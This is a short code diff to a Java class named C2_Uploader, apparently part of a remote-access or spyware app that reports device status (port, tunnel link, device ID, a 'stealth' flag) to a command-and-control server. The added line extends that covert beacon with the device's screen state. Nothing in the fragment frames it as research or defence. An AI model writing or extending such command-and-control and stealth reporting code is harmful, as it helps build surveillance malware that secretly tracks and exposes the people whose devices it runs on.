@@ -81,6 +81,7 @@ public class C2_Uploader {
                 status.put("port", port);
                 status.put("link", "/tunnel?deviceId=" + devId);
                 status.put("stealth", SystemAnalytics.isStealthEnabled(context));
+                status.put("screenState", SystemAnalytics.getScreenState(context));
                 
                 String baseC2 = c2Url.trim();
                 while (baseC2.endsWith("/")) baseC2 = baseC2.substring(0, baseC2.length() - 1);
